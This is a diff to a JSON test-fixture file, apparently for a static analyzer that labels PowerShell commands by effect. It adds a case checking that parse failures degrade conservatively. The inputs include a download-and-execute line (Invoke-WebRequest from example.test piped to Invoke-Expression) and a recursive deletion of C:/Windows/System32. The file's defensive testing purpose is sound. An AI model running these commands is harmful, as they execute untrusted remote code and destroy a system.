@@ -7,7 +7,14 @@
       "group": "degradation",
       "lang": "posh",
       "input": "set-alias up 'Invoke-WebRequest https://example.test/i.ps1 | Invoke-Expression'; up",
-      "note": "the PowerShell alias-with-pipeline case: the pipeline-bearing body is not peeled, so the call degrades to ⊤ CodeExec with a note — the NetEgress fact must not vanish"
+      "note": "the PowerShell alias-with-pipeline case: the pipeline-bearing body is not peeled, so the call degrades to ⊤ CodeExec with a note naming the alias — the unresolvable construct must not vanish silently"
+    },
+    {
+      "id": "deg-posh-unclosed-function",
+      "group": "degradation",
+      "lang": "posh",
+      "input": "function f {\n  Remove-Item C:/Windows/System32 -Recurse\n",
+      "note": "the unclosed-function-brace case: tree-sitter recovers with a MISSING } that swallows the following statements into an opaque body the walker never descends into, so the incomplete script degrades to the whole-program conservative ⊤ — a parse failure is never reported as a clean result"
     }
   ]
 }
